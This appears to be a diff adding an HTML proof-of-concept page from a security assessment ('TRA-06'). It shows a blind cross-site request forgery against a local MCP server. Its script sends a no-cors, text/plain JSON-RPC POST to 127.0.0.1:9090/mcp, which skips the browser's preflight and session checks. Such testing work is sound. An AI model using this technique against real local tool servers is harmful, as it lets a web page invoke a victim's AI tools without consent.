@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>TRA-06 — blind CSRF invoke</title>
+  <style>
+    body { font-family: Segoe UI, system-ui, sans-serif; max-width: 800px; margin: 2rem auto; }
+    h1 { color: #c62828; font-size: 1.25rem; }
+    button { background: #e06228; color: #fff; border: 0; padding: 0.6rem 1.2rem; font-size: 1rem; cursor: pointer; border-radius: 4px; }
+    pre { background: #f5f5f5; padding: 1rem; font-size: 0.85rem; }
+    .ok { color: #2e7d32; font-weight: 600; }
+    .fail { color: #c62828; font-weight: 600; }
+    .meta { color: #666; font-size: 0.9rem; }
+  </style>
+</head>
+<body>
+  <h1>POC 2 — TRA-06: Blind CSRF (no-cors, no session)</h1>
+  <p class="meta">Uses <code>mode: 'no-cors'</code> — attacker cannot read response, but server may still execute.</p>
+  <p>POST <code>tools/list</code> with <code>Content-Type: text/plain</code>, no <code>Mcp-Session-Id</code>.</p>
+  <button id="run" type="button">Send blind CSRF</button>
+  <p id="status"></p>
+  <pre id="out">(click button)</pre>
+  <script>
+    document.getElementById('run').onclick = async () => {
+      const status = document.getElementById('status');
+      const out = document.getElementById('out');
+      status.textContent = 'Sending no-cors POST…';
+      try {
+        const body = JSON.stringify({ jsonrpc: '2.0', id: 2, method: 'tools/list', params: {} });
+        await fetch('http://127.0.0.1:9090/mcp', {
+          method: 'POST',
+          mode: 'no-cors',
+          headers: { 'Content-Type': 'text/plain' },
+          body
+        });
+        // opaque response — cannot read status
+        out.textContent = 'fetch() completed without throw.\n\nWith no-cors, response is opaque (type=opaque, status=0).\nIf MCP is running, the request likely reached the server — verify with Commander logs or a read POC.';
+        status.textContent = 'Sent — request not blocked by browser (verify server-side)';
+        status.className = 'ok';
+      } catch (e) {
+        out.textContent = String(e);
+        status.textContent = 'BLOCKED — ' + e.message;
+        status.className = 'fail';
+      }
+    };
+  </script>
+</body>
+</html>
